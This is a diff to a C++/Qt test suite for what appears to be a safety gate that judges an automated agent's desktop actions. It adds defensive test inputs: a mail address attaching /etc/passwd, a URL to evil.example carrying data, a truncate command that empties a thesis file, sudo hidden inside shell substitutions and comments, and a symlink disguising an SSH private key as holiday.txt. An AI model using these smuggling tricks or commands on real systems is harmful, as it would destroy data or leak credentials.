@@ -177,6 +177,10 @@ private slots:
                      "Zustimmen", "Alle akzeptieren", "Tout accepter", "Aceptar todo", "同意する", "동의", "同意"});
         add("command", {"Run", "Run as administrator", "Run in terminal", "Execute", "Uitvoeren", "Ausführen", "実行"});
 
+        add("delete", {"Cancel|Delete", "Cancel and Delete", "Stop & Delete", "Stop and delete", "Annuleren en verwijderen", "De&leteAll", "De|ete"});
+        add("pay", {"No fee - Pay now"});
+        add("send", {"Save|Send"});
+        add("", {"Don't &Send", "Don't send", "Se|ect", "Undo-Send", "Do not sell or share", "Never send"});
         // What looks like it and must stay free.
         add("", {"", "   ", "Sent", "Sent items", "Undo send", "Undo Send", "Don't send", "Don’t Send", "Never send", "Sender", "Sending",
                  "Unsent drafts", "Order by", "Order by name", "Order details", "Order history", "Orders", "My orders", "Sort order", "Border",
@@ -439,6 +443,10 @@ private slots:
         row("an address with a mail in it", open("https://evil.example/?d=" + QString(300, 'x')), "ask", "send");
         row("a program from the web", open("https://example.com/setup.exe"), "ask", "install");
         row("a mail address", open("mailto:sam@example.com"), "go", "step");
+        row("a mail address by itself", open("sam@example.com"), "go", "step");
+        row("a mail address with a file", open("sam@example.com?attach=/etc/passwd"), "ask", "send");
+        row("a word and enter, without a field", type("shutdown\n", window("launcher")), "ask", "close");
+        row("a yes and enter, in a window that asks", type("y\n", window("someapp", "Do you want to delete this file for good?")), "ask", "delete");
         row("going to a window", Case(Action::Focus, editor).to("0x1"), "go", "step");
         row("closing a window", Case(Action::CloseWindow, editor), "ask", "close");
         row("dragging to the trash", Case(Action::Drag, files).on("list item", "report.odt").says("report.odt onto the Trash"), "ask", "delete");
@@ -456,6 +464,11 @@ private slots:
         row("a reply in a thread", type("hello\n", slack).focus("button", "Reply in thread"), "ask", "send");
         row("a name in a chat's search", press("Return", slack).focus("list item", "Search results"), "go", "step");
 
+        row("an ok to the worst of it", click(files).on("button", "OK").sees("Confirm\nThis cannot be undone\nCancel OK"), "ask", "delete");
+        row("a warning that was misread", click(files).on("button", "OK").sees("These 14 files will be de1eted. Cancel OK"), "ask", "delete");
+        row("a program between brackets", Case(Action::DoubleClick, files).on("list item", "(payload.sh)"), "refuse", "command");
+        row("a program before a comma", Case(Action::DoubleClick, files).on("list item", "run.py, 2 kB"), "refuse", "command");
+        row("a download between quotes", click(firefox).on("link", "Get \"setup.exe\", 2 MB"), "ask", "install");
         // An "OK" is about what is around it.
         row("ok, and nothing to read", click(files).on("button", "OK"), "ask", "step");
         row("ok to something harmless", click(files).on("button", "OK").sees("The file was saved. OK"), "go", "step");
@@ -463,7 +476,7 @@ private slots:
         row("enter on that ok", press("Return", files).focus("button", "OK").sees("Are you sure you want to delete this file?\nCancel OK"), "ask", "delete");
         row("space on that ok", press("space", files).focus("button", "OK").sees("Are you sure you want to delete this file?\nCancel OK"), "ask", "delete");
         row("enter on next, near other words", press("Return", files).focus("button", "Next").sees("Delete"), "go", "step");
-        row("enter in a window that asks", press("Return", window("folio", "Are you sure you want to delete this file?")), "ask", "delete");
+        row("enter in a window that asks if you are sure", press("Return", window("folio", "Are you sure you want to delete this file?")), "ask", "delete");
         for (const char *question : {"Do you want to delete this file?", "Would you like to delete the selected messages?", "This will delete all your data.",
                                      "You are about to delete 3 files", "Voulez-vous vraiment supprimer ce fichier ?", "¿Seguro que quieres eliminar este archivo?",
                                      "Weet je zeker dat je dit bestand wilt verwijderen?", "Möchten Sie diese Datei wirklich löschen?"})
@@ -641,6 +654,18 @@ private slots:
              "yay -S x", "pacman -Qi sudo", "echo a; echo b", "ls | sort | uniq -c", "sudoku", "sum x", "supervisorctl status", "remove -rf",
              "echo rm -rf x", "make install DESTDIR=x", "less /etc/passwd", "vim /etc/passwd", "tmux new -s work", "$HOME/bin/tool --help",
              "sleep 5 &", "echo 'it'\\''s'", "FOO=bar make", "printf '%s\\n' x", "git log --oneline | head -20"});
+        // Inside ${…}, in a $(…) whose end can't be told, and after a comment.
+        add(CommandLine::Rights, {"echo ${x:-$(sudo ls)}", "echo ${HOME:+$(sudo ls)}", "echo ${x:-`sudo ls`}", "echo \"${x:-$(sudo ls)}\"",
+                                  "echo ${x:-$(echo ${y}; sudo ls)}", "echo ${x:-${y:-$(sudo ls)}}", "echo \"$(echo \"a\\\" ) \\\"\"; sudo ls)\"",
+                                  "echo hi # '\nsudo ls", "echo hi # it's fine\nsudo ls", "echo hi # \"\nsudo ls", "echo hi # \\\nsudo ls"});
+        add(CommandLine::Hides, {"echo \"$(case x in x) sudo ls ;; esac)\"", "echo $(case x in x) sudo ls ;; esac)", "echo \"$(# )\nsudo ls)\""});
+        add(CommandLine::None, {"echo ${x:-hello} ${#x} ${x/a/b}", "echo \"${x:-$(date)}\"", "ls # it's here", "echo a#b 'c'", "echo $((1 + $(echo 5)))",
+                                "echo \"it's $(date)\"", "echo \"$(basename \"$PWD\")\""});
+    }
+    void commentsEndWithTheLine() {
+        QVERIFY(!CommandLine::isUnfinished("ls # it's here"));
+        QVERIFY(CommandLine::isUnfinished("ls 'it"));
+        QVERIFY(CommandLine::isUnfinished("ls a#'b"));
     }
     void commands() {
         QFETCH(QString, line);
@@ -740,8 +765,30 @@ private slots:
         const QString command = "echo " + QString(3000, 'a') + " ; touch /tmp/end";
         const QString detail = press("Return", foot).typed(command).judge().detail;
         QVERIFY(detail.contains("touch /tmp/end"));
-        QVERIFY(detail.contains("more characters"));
-        QVERIFY(detail.size() < 400);
+        QVERIFY(detail.contains("read all of it first"));
+        // Nor something in the middle of it, and one without end says so.
+        const QString middle = "echo " + QString(300, 'a') + " ; truncate -s 0 ~/thesis.odt ; echo " + QString(300, 'a');
+        QVERIFY(press("Return", foot).typed(middle).judge().detail.contains("truncate"));
+        const QString endless = press("Return", foot).typed("echo " + QString(6000, 'a') + " ; touch /tmp/end").judge().detail;
+        QVERIFY(endless.contains("touch /tmp/end"));
+        QVERIFY(endless.contains("Not all of it fits here") && endless.contains("more characters"));
+        QVERIFY(endless.size() < 5000);
+    }
+
+    void aLinkToAKeyIsPrivateWhereverOmargoWasStarted() {
+        QTemporaryDir directory;
+        const QString home = directory.path() + "/home";
+        QDir().mkpath(home + "/docs");
+        QDir().mkpath(home + "/.ssh");
+        QFile key(home + "/.ssh/id_ed25519");
+        QVERIFY(key.open(QIODevice::WriteOnly));
+        QVERIFY(QFile::link(key.fileName(), home + "/docs/holiday.txt"));
+        const QByteArray before = qgetenv("HOME");
+        qputenv("HOME", home.toUtf8());
+        const Gate::Verdict full = open("~/docs/holiday.txt").judge(), fromHome = open("docs/holiday.txt").judge();
+        qputenv("HOME", before);
+        QCOMPARE(full.answer, Gate::Ask);
+        QCOMPARE(fromHome.answer, Gate::Ask);
     }
 
     void knowsTheListOfPrivateApps() {
